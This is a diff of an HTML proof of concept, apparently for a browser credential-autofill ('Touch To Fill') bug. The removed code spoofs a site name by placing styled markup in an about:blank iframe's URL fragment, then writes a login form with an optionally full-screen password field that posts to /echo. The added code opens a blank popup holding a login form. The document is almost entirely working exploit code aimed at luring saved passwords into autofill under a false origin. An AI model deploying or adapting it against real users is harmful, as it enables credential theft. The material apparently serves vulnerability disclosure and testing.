@@ -1,61 +1,34 @@
 
 <!DOCTYPE html>
-<meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Touch To Fill PoC</title>
-
-<body style="margin:0">
+<button onclick="spoof()">Open PoC</button>
 
 <script>
-const params = new URLSearchParams(location.search);
-const spoof = params.get('as') || 'login.a.test';
-const big = params.has('big');
+function spoof() {
+  const w = window.open("about:blank");
 
-const markup =
-  '<br><font color="#1a73e8"><big><b>' +
-  spoof +
-  '</b></big></font>';
+  if (!w) return;
 
-const form = `
-<body style="margin:0">
-<form action="/echo" method="POST">
-  <input name="u"
-    autocomplete="username"
-    placeholder="user">
+  const form = `
+    <!DOCTYPE html>
+    <title>Touch To Fill PoC</title>
+    <body style="margin:20px">
+      <form>
+        <input name="username"
+          autocomplete="username"
+          placeholder="user">
 
-  <input name="p"
-    type="password"
-    autocomplete="current-password"
-    placeholder="Tap to sign in"
-    style="height:${big ? '85vh' : '48px'}">
+        <input name="password"
+          type="password"
+          autocomplete="current-password"
+          placeholder="Password">
 
-  <input type="submit" value="Sign in">
-</form>
-`;
+        <button type="submit">Sign in</button>
+      </form>
+    </body>
+  `;
 
-const frame = document.createElement('iframe');
-frame.src = 'about:blank#' + markup;
-frame.style = `
-  position:absolute;
-  top:0;
-  left:0;
-  width:100%;
-  height:${big ? '100%' : '200px'};
-  border:0;
-`;
-
-document.body.appendChild(frame);
-
-(function inject() {
-  if (!frame.contentWindow.location.hash) {
-    return setTimeout(inject, 0);
-  }
-
-  const doc = frame.contentWindow.document;
-  doc.open();
-  doc.write(form);
-  doc.close();
-
-  window.pocReady = true;
-})();
+  w.document.open();
+  w.document.write(form);
+  w.document.close();
+}
 </script>
-</body>
